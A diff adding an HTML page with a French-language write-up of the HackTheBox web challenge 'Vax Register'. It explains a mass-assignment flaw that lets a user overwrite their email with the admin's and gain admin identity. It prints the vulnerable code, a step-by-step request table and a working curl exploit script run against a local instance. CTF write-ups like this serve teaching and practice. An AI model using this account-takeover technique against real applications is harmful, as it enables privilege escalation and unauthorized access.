@@ -1,0 +1,609 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — Vax Register</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">Web · Mass-Assignment</div>
+    <h1>Vax <span class="hl">Register</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>HackTheBox</strong></span>
+      <span class="meta-item">Category <strong>Web</strong></span>
+      <span class="meta-item">Cible <strong>http://127.0.0.1:1337</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      Application Node/Express « COVID-19 Vaccine Pre-Registration ». Cible exploitée :
+      <code>http://127.0.0.1:1337</code> (instance Docker locale ; le vrai challenge tourne sur une instance
+      HTB distante). Flag <strong>non récupéré</strong> — seule l'instance locale a été exploitée, elle ne
+      contient que le faux flag <code>HTB{f4k3_fl4g_f0r_t3st1ng}</code> (placeholder du build). Voir la
+      section Flag.
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    Le flag n'est affiché sur <code>/home</code> que si l'utilisateur authentifié a pour <code>username</code>
+    la valeur <code>admin</code>. L'identité est portée uniquement par l'<strong>email</strong> inscrit dans
+    le JWT. Une faille de <strong>mass-assignment</strong> dans <code>/api/enroll</code> permet d'écraser la
+    colonne <code>email</code> de sa propre ligne avec celle de l'admin (<code>admin@vax-prereg.gov</code>).
+    Après un re-login, le JWT porte l'email de l'admin ; <code>/home</code> résout alors la ligne admin et
+    rend le flag.
+  </p>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECONNAISSANCE ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <h3>Stack</h3>
+
+  <ol class="step-list">
+    <li>Express 4 + <code>body-parser</code> + <code>cookie-parser</code>.</li>
+    <li>Rendu Nunjucks (<code>autoescape: true</code>).</li>
+    <li>Base SQLite via <code>sqlite-async</code> (requêtes paramétrées partout… sauf le nom des colonnes).</li>
+    <li>Sessions par JWT HS256 (<code>jsonwebtoken</code>), secret aléatoire de 15 caractères généré au build
+        (<code>Dockerfile</code>) → non brute-forçable, pas d'attaque sur le JWT.</li>
+  </ol>
+
+  <h3>Endpoints (challenge/routes/index.js)</h3>
+
+<div class="code-block"><span class="keyword">POST</span> /api/register   <span class="comment"># crée un compte (checkUser interdit un username/email déjà pris)</span>
+<span class="keyword">POST</span> /api/login      <span class="comment"># vérifie username+password, signe un JWT {email: user.email} dans le cookie session</span>
+<span class="keyword">GET</span>  /home           <span class="comment"># (auth) getUser(jwt.email) → si username == "admin", rend adminStats.flag dans form.html</span>
+<span class="keyword">POST</span> /api/enroll     <span class="comment"># (auth) enregistre les champs du formulaire via addRecord</span>
+<span class="keyword">GET</span>  /logout</div>
+
+  <h3>Gating du flag (routes/index.js, route /home)</h3>
+
+<div class="code-block"><span class="keyword">if</span> (user.username == <span class="string">"admin"</span>) {
+    <span class="keyword">return</span> db.getStats().then(adminStats =&gt; res.render(<span class="string">'form.html'</span>, { formData, adminStats }));
+}</div>
+
+  <div class="callout info">
+    <span class="callout-icon">📄</span>
+    <span>Côté vue, <code>form.html</code> : <code>{% if adminStats %} ... &lt;p&gt;{{ adminStats.flag }}&lt;/p&gt; ... {% endif %}</code>.
+    Le flag n'apparaît donc que si <code>adminStats</code> est transmis — c'est-à-dire si <code>username == "admin"</code>.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ VULNÉRABILITÉ ══ -->
+  <h2 class="w2">Vulnérabilité</h2>
+
+  <h3>Mass-assignment dans Database.addRecord (challenge/database.js)</h3>
+
+<div class="code-block"><span class="keyword">for</span> (<span class="keyword">const</span> [ key, value ] <span class="keyword">of</span> Object.entries(userRecords)) {
+    <span class="keyword">if</span> (key.match(/^[a-z0-9_]+$/i)) {          <span class="comment">// filtre les NOMS de colonnes</span>
+        validFields += <span class="string">`, ${key} = ?`</span>;          <span class="comment">// clé JSON -&gt; nom de colonne, directement</span>
+        fieldRecords.push(userRecords[key]);
+    }
+}
+<span class="keyword">let</span> sqlQuery = <span class="string">`UPDATE userData SET ${validFields.substring(1)} WHERE username = ?`</span>;</div>
+
+  <p>
+    Les <strong>clés</strong> du JSON envoyé à <code>/api/enroll</code> deviennent les colonnes mises à jour.
+    Le filtre <code>/^[a-z0-9_]+$/i</code> bloque une injection SQL dans le nom de colonne, mais n'empêche pas
+    d'utiliser un <strong>vrai</strong> nom de colonne non prévu par le formulaire. Le front n'envoie jamais
+    <code>email</code>, mais rien côté serveur ne l'interdit : on peut donc réécrire la colonne
+    <code>email</code> de sa propre ligne.
+  </p>
+
+  <h3>Deux détails rendent l'attaque possible</h3>
+
+  <ol class="step-list">
+    <li>La colonne <code>email</code> n'a <strong>pas</strong> de contrainte <code>UNIQUE</code> (seul
+        <code>username</code> en a — cf. le <code>CREATE TABLE</code> dans <code>migrate()</code>). On peut
+        donc dupliquer l'email de l'admin.</li>
+    <li>L'identité admin sur <code>/home</code> ne dépend que de l'email porté par le JWT. <code>getUser</code>
+        fait <code>SELECT username FROM userData WHERE email = ?</code> et renvoie la <strong>première</strong>
+        ligne ; l'admin ayant <code>id = 1</code>, il sort en premier → <code>username == "admin"</code>.</li>
+  </ol>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOITATION ══ -->
+  <h2 class="w3">Exploitation</h2>
+
+  <h3>Chaîne confirmée en local (le script sort bien le flag)</h3>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Requête</th><th>Effet</th></tr>
+    <tr>
+      <td>1</td>
+      <td><code>POST /api/register</code> <code>{"username":"pwn","password":"pwnpass","email":"pwn@x.com"}</code></td>
+      <td>crée le compte attaquant</td>
+    </tr>
+    <tr>
+      <td>2</td>
+      <td><code>POST /api/login</code> <code>{"username":"pwn","password":"pwnpass"}</code></td>
+      <td>JWT <code>{email: pwn@x.com}</code> dans le cookie <code>session</code></td>
+    </tr>
+    <tr>
+      <td>3</td>
+      <td><code>POST /api/enroll</code> <code>{"email":"admin@vax-prereg.gov"}</code></td>
+      <td>la colonne <code>email</code> de notre ligne prend l'email de l'admin</td>
+    </tr>
+    <tr>
+      <td>4</td>
+      <td><code>POST /api/login</code> (re-login, mêmes identifiants)</td>
+      <td><code>loginUser</code> renvoie désormais <code>admin@vax-prereg.gov</code> → nouveau JWT avec l'email admin</td>
+    </tr>
+    <tr>
+      <td>5</td>
+      <td><code>GET /home</code></td>
+      <td><code>getUser('admin@vax-prereg.gov')</code> renvoie la ligne admin (id=1) → <code>username == "admin"</code> → le flag est rendu dans la page</td>
+    </tr>
+  </table>
+
+  <h3>Script d'exploitation</h3>
+
+<div class="code-block"><span class="comment">#!/bin/bash</span>
+set -e
+URL=<span class="string">"${1:-http://127.0.0.1:1337}"</span>
+U=<span class="string">"pwn_$RANDOM"</span>; P=<span class="string">"pwnpass"</span>; JAR=$(mktemp)
+ADMIN_EMAIL=<span class="string">"admin@vax-prereg.gov"</span>
+
+<span class="comment"># 1. Register</span>
+curl -s <span class="string">"$URL/api/register"</span> -H <span class="string">'Content-Type: application/json'</span> \
+  --data-raw <span class="string">"{\"username\":\"$U\",\"password\":\"$P\",\"email\":\"$U@x.com\"}"</span>
+
+<span class="comment"># 2. Login (JWT email = $U@x.com)</span>
+curl -s -c <span class="string">"$JAR"</span> <span class="string">"$URL/api/login"</span> -H <span class="string">'Content-Type: application/json'</span> \
+  --data-raw <span class="string">"{\"username\":\"$U\",\"password\":\"$P\"}"</span>
+
+<span class="comment"># 3. Enroll : mass-assignment sur la colonne email</span>
+curl -s -b <span class="string">"$JAR"</span> <span class="string">"$URL/api/enroll"</span> -H <span class="string">'Content-Type: application/json'</span> \
+  --data-raw <span class="string">"{\"email\":\"$ADMIN_EMAIL\"}"</span>
+
+<span class="comment"># 4. Re-login : le JWT porte maintenant l'email admin</span>
+curl -s -c <span class="string">"$JAR"</span> <span class="string">"$URL/api/login"</span> -H <span class="string">'Content-Type: application/json'</span> \
+  --data-raw <span class="string">"{\"username\":\"$U\",\"password\":\"$P\"}"</span>
+
+<span class="comment"># 5. Récupération du flag</span>
+curl -s -b <span class="string">"$JAR"</span> <span class="string">"$URL/home"</span> | grep -oE <span class="string">'HTB\{[^}]*\}'</span> | head -n1</div>
+
+  <h3>Sortie obtenue en local</h3>
+
+<div class="code-block">[1] Register...   {<span class="string">"message"</span>:<span class="string">"User registered successfully!"</span>}
+[2] Login...      {<span class="string">"message"</span>:<span class="string">"User authenticated successfully!"</span>}
+[3] Enroll...     {<span class="string">"message"</span>:<span class="string">"Your submission is saved successfully!"</span>}
+[4] Re-login...   {<span class="string">"message"</span>:<span class="string">"User authenticated successfully!"</span>}
+[5] GET /home →   HTB{f4k3_fl4g_f0r_t3st1ng}</div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FLAG ══ -->
+  <h2 class="w4">Flag</h2>
+
+  <p>
+    <strong>Non résolu contre une instance réelle.</strong> L'exploitation n'a été menée que contre le build
+    Docker local (<code>http://127.0.0.1:1337</code>), dont la migration (<code>database.js</code>) insère un
+    faux flag codé en dur :
+  </p>
+
+<div class="code-block"><span class="keyword">INSERT INTO</span> adminStats (total_applications,total_diagnosed,flag)
+<span class="keyword">VALUES</span> (<span class="number">53400</span>,<span class="number">12500</span>,<span class="string">'HTB{f4k3_fl4g_f0r_t3st1ng}'</span>);</div>
+
+  <p>
+    Le transcript ne contient donc que ce placeholder : <code>HTB{f4k3_fl4g_f0r_t3st1ng}</code>. Le vrai flag
+    s'obtient en lançant le même script contre l'instance distante HTB du challenge :
+  </p>
+
+<div class="code-block">./exploit.sh http://&lt;IP_CIBLE&gt;:&lt;PORT&gt;</div>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Honnêteté sur le flag : la valeur ci-dessous est le <strong>placeholder local</strong> du build
+    Docker, pas le flag de l'instance HTB réelle (jamais exploitée ici).</span>
+  </div>
+
+  <!-- ══ FLAG BOX ══ -->
+  <div class="flag-box">
+    <div class="flag-label">⚠ Flag placeholder — build Docker local</div>
+    <div class="flag-value">HTB{<span class="word">f4k3_fl4g_f0r_t3st1ng</span>}</div>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>Prise de pied</td>
+      <td><span class="badge blue">register + login</span></td>
+      <td>Compte attaquant + JWT <code>{email: pwn@x.com}</code></td>
+    </tr>
+    <tr>
+      <td>Écrasement d'identité</td>
+      <td><span class="badge blue">mass-assignment /api/enroll</span></td>
+      <td>Colonne <code>email</code> réécrite en <code>admin@vax-prereg.gov</code></td>
+    </tr>
+    <tr>
+      <td>Montée en privilège</td>
+      <td><span class="badge blue">re-login</span></td>
+      <td>Nouveau JWT portant l'email admin</td>
+    </tr>
+    <tr>
+      <td>Lecture du flag</td>
+      <td><span class="badge green">GET /home</span></td>
+      <td><code>username == "admin"</code> → <code>adminStats.flag</code> rendu</td>
+    </tr>
+    <tr>
+      <td>Flag</td>
+      <td><span class="badge red">placeholder local</span></td>
+      <td>Seule l'instance Docker locale exploitée → faux flag du build</td>
+    </tr>
+  </table>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FILES ══ -->
+  <h2 class="intro">Fichiers clés</h2>
+
+  <table class="summary-table">
+    <tr><th>Fichier</th><th>Rôle</th></tr>
+    <tr><td><code>challenge/database.js</code></td><td><code>addRecord</code> (mass-assignment), schéma (<code>email</code> sans <code>UNIQUE</code>), faux flag dans <code>adminStats</code></td></tr>
+    <tr><td><code>challenge/routes/index.js</code></td><td><code>/api/enroll</code>, <code>/api/login</code> (JWT <code>{email}</code>), <code>/home</code> (gating <code>username == "admin"</code>)</td></tr>
+    <tr><td><code>challenge/middleware/AuthMiddleware.js</code></td><td>Décode le JWT, expose <code>req.data.email</code></td></tr>
+    <tr><td><code>challenge/helpers/JWTHelper.js</code></td><td>JWT HS256, secret aléatoire (non attaquable)</td></tr>
+    <tr><td><code>challenge/views/form.html</code></td><td>Rend <code>adminStats.flag</code></td></tr>
+    <tr><td><code>Dockerfile</code></td><td>Génère secret + mot de passe admin au build</td></tr>
+  </table>
+
+  <hr>
+
+</div>
+</body>
+</html>
